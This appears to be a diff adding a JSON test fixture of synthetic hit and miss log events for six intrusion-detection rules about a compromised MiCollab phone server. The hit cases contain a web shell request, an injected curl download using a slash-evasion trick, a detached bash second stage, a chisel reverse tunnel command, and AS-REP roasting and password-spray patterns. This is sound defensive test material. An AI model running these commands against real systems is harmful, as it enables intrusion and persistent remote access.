@@ -1,0 +1,77 @@
+{
+  "H1": {
+    "hit": [
+      {"name": "PHP upload, then web shell request", "events": [
+        {"_index": "logs-apache.access-*", "@timestamp": -30, "source.ip": "198.51.100.7", "http.request.method": "POST", "url.path": "/awcuser/cgi-bin/vcs_conf_schedule"},
+        {"_index": "logs-apache.access-*", "@timestamp": -29, "source.ip": "198.51.100.7", "http.request.method": "GET", "url.path": "/awc/slides/w1.php", "url.query": "c=id"}]}
+    ],
+    "miss": [
+      {"name": "staff upload slides and view an image", "events": [
+        {"_index": "logs-apache.access-*", "source.ip": "10.1.1.5", "http.request.method": "POST", "url.path": "/awcuser/cgi-bin/vcs_conf_schedule"},
+        {"_index": "logs-apache.access-*", "source.ip": "10.1.1.5", "http.request.method": "GET", "url.path": "/ucs/micollab/version.json"},
+        {"_index": "logs-apache.access-*", "source.ip": "10.1.1.5", "http.request.method": "GET", "url.path": "/awc/slides/plan/slide1.png"}]}
+    ]
+  },
+  "H2": {
+    "hit": [
+      {"name": "injected file name runs a hidden download", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.os.type": "linux", "host.name": "micollab", "user.name": "www", "process.parent.name": "vcs_conf_schedule", "process.command_line": "sh -c curl -o ${PWD:0:1}tmp${PWD:0:1}r2.sh"}]},
+      {"name": "detached second stage", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.os.type": "linux", "host.name": "micollab", "user.name": "www", "process.parent.name": "sh", "process.command_line": "setsid nohup bash /tmp/r2.sh"}]},
+      {"name": "reverse tunnel", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.os.type": "linux", "host.name": "micollab", "user.name": "root", "process.parent.name": "bash", "process.command_line": "/tmp/chisel client 198.51.100.9:443 R:socks"}]}
+    ],
+    "miss": [
+      {"name": "normal administration", "events": [
+        {"_index": "logs-endpoint.events.process-*", "host.os.type": "linux", "host.name": "micollab", "user.name": "root", "process.parent.name": "bash", "process.command_line": "iptables -S INPUT"},
+        {"_index": "logs-endpoint.events.process-*", "host.os.type": "linux", "host.name": "micollab", "user.name": "root", "process.parent.name": "cron", "process.command_line": "nohup /usr/sbin/backup.sh"}]}
+    ]
+  },
+  "H3": {
+    "hit": [
+      {"name": "user list sprayed for roastable accounts", "events": [
+        {"_index": "logs-system.security-*", "_repeat": 8, "event.code": "4768", "winlog.channel": "Security", "winlog.event_id": "4768", "source.ip": "192.0.2.10", "winlog.event_data.TargetUserName": "guess{n}", "winlog.event_data.Status": "0x6", "winlog.event_data.PreAuthType": "-"},
+        {"_index": "logs-system.security-*", "event.code": "4768", "winlog.channel": "Security", "winlog.event_id": "4768", "source.ip": "192.0.2.10", "winlog.event_data.TargetUserName": "svc-fax", "winlog.event_data.Status": "0x0", "winlog.event_data.PreAuthType": "0"}]}
+    ],
+    "miss": [
+      {"name": "normal logons", "events": [
+        {"_index": "logs-system.security-*", "_repeat": 20, "event.code": "4768", "winlog.channel": "Security", "winlog.event_id": "4768", "source.ip": "10.1.1.5", "winlog.event_data.TargetUserName": "user{n}", "winlog.event_data.Status": "0x0", "winlog.event_data.PreAuthType": "2"}]},
+      {"name": "one known legacy account", "esql_only": true, "events": [
+        {"_index": "logs-system.security-*", "_repeat": 20, "event.code": "4768", "winlog.channel": "Security", "winlog.event_id": "4768", "source.ip": "10.1.1.9", "winlog.event_data.TargetUserName": "svc-legacy", "winlog.event_data.Status": "0x0", "winlog.event_data.PreAuthType": "0"}]}
+    ]
+  },
+  "H4": {
+    "hit": [
+      {"name": "passcodes tried as domain passwords", "events": [
+        {"_index": "logs-system.security-*", "_repeat": 40, "@timestamp": -90, "event.code": "4625", "source.ip": "192.0.2.10", "winlog.event_data.TargetUserName": "user{n}"}]}
+    ],
+    "miss": [
+      {"name": "one user with an old saved password", "events": [
+        {"_index": "logs-system.security-*", "_repeat": 60, "@timestamp": -90, "event.code": "4625", "source.ip": "10.1.1.5", "winlog.event_data.TargetUserName": "alex"}]}
+    ]
+  },
+  "H5": {
+    "hit": [
+      {"name": "phone server opens SMB to a domain controller", "events": [
+        {"_index": "logs-panw.panos-*", "source.ip": "192.0.2.10", "destination.ip": "10.0.0.5", "destination.port": 445}]}
+    ],
+    "miss": [
+      {"name": "directory sync over LDAP", "events": [
+        {"_index": "logs-panw.panos-*", "source.ip": "192.0.2.10", "destination.ip": "10.0.0.5", "destination.port": 636}]},
+      {"name": "a workstation uses SMB", "events": [
+        {"_index": "logs-panw.panos-*", "source.ip": "10.1.1.5", "destination.ip": "10.0.0.5", "destination.port": 445}]}
+    ]
+  },
+  "H6": {
+    "hit": [
+      {"name": "chisel binary by hash", "events": [
+        {"_index": "logs-endpoint.events.*", "host.name": "micollab", "process.hash.sha256": "cca9accd3c1554703ab11eb9c10b146d9d8a84ea165450003200de1ebbc2ac4c"}]},
+      {"name": "request from a listed address", "events": [
+        {"_index": "logs-apache.access-*", "source.ip": "@refang:204.76.203[.]204", "url.path": "/ucs/micollab/version.json"}]}
+    ],
+    "miss": [
+      {"name": "a different address in the same range", "events": [
+        {"_index": "logs-apache.access-*", "source.ip": "@refang:204.76.203[.]20", "url.path": "/"}]}
+    ]
+  }
+}
